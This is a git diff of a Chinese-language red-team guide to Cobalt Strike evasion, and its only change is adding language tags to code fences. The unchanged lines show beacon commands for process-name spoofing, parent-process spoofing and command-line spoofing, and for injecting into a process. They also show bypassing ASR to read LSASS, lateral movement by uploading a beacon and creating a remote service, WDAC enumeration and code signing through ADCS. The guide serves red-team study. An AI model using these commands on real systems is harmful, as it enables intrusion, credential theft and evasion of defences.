@@ -70,7 +70,7 @@ Artifact Kit 包含载荷工件的源代码，用于开发沙箱安全的工件�
 
 **示例 Malleable C2 stage 块配置**:
 
-```
+```text
 stage {
     set userwx "false";
     set cleanup "true";
@@ -97,7 +97,7 @@ AMSI (反恶意软件扫描接口) 被 PowerShell、VBScript、JavaScript、VBA 
 
 **Spawnto 更改**:
 
-```
+```text
 beacon> spawnto x64 %windir%\sysnative\dllhost.exe
 beacon> spawnto x86 %windir%\syswow64\dllhost.exe
 ```
@@ -108,7 +108,7 @@ beacon> spawnto x86 %windir%\syswow64\dllhost.exe
 
 **PPID 欺骗**:
 
-```
+```text
 beacon> ppid 2704    # 设置 explorer 为父进程
 ```
 
@@ -117,7 +117,7 @@ beacon> ppid 2704    # 设置 explorer 为父进程
 
 **命令行伪造**:
 
-```
+```text
 beacon> argue C:\Windows\system32\cmd.exe /c ping 127.0.0.1 -n 10
 ```
 
@@ -139,7 +139,7 @@ beacon> argue C:\Windows\system32\cmd.exe /c ping 127.0.0.1 -n 10
 
 **示例 — 系统级隐藏**:
 
-```
+```text
 beacon> inject 2796 x64 smb     # 注入到 amazon-ssm-agent.exe
 beacon> spawnto x64 %ProgramFiles%\Amazon\SSM\ssm-agent-worker.exe
 ```
@@ -164,7 +164,7 @@ beacon> spawnto x64 %ProgramFiles%\Amazon\SSM\ssm-agent-worker.exe
 
 **混淆**:
 
-```
+```text
 post-ex {
     set pipename "totally_not_beacon, legitPipe_##";
 }
@@ -334,7 +334,7 @@ DetourTransactionCommit();
 
 **SpawnTo 控制**:
 
-```
+```text
 beacon> spawnto x64 %windir%\sysnative\notepad.exe
 beacon> spawnto x86 %windir%\syswow64\notepad.exe
 ```
@@ -373,7 +373,7 @@ beacon> spawnto x86 %windir%\syswow64\notepad.exe
 
 ### RWX Cleanup
 
-```
+```text
 stage {
     set userwx "false";    # 使用 RW → RX 而非 RWX
     set cleanup "true";     # 清理反射加载器内存区域
@@ -414,7 +414,7 @@ ASR 规则列表（重点关注的）:
 
 **枚举 ASR 规则**:
 
-```
+```sql
 # GPO 枚举
 Get-DomainGPO -Name ASR -Properties GpcFileSysPath
 # 注册表枚举
@@ -472,7 +472,7 @@ End Sub
 - ASR 仅阻止 Sysinternals PsExec 实现
 - 手动创建并启动服务仍可工作
 
-```
+```text
 beacon> cd \\wkstn-2\admin$
 beacon> upload /root/beacon-svc.exe
 beacon> run sc \\wkstn-2 create RandoService binPath= C:\Windows\beacon-svc.exe
@@ -493,7 +493,7 @@ beacon> run sc \\wkstn-2 start RandoService
 - ASR 阻止以 PROCESS_VM_READ 权限打开 LSASS 句柄
 - **WerFault 绕过**: 将 spawnto 设置为 WerFault.exe
 
-```
+```text
 beacon> spawnto x64 C:\Windows\System32\WerFault.exe
 ```
 
@@ -505,7 +505,7 @@ beacon> spawnto x64 C:\Windows\System32\WerFault.exe
 
 ### WDAC 策略枚举
 
-```
+```text
 # GPO 枚举
 Get-DomainGPO -Name *WDAC* -Properties GpcFileSysPath
 # 提取 p7b 策略文件
@@ -550,7 +550,7 @@ WDAC 信任规则类型:
 
 **利用 ADCS 获取签名证书**:
 
-```
+```text
 # 生成密钥对
 keytool -genkey -alias server -keyalg RSA -keysize 2048 -keystore keystore.jks
 # 生成 CSR
@@ -562,7 +562,7 @@ keytool -import -trustcacerts -alias server -file certnew.p7b -keystore keystore
 
 **Malleable C2 代码签名**:
 
-```
+```text
 code-signer {
     set keystore "keystore.jks";
     set password "password";
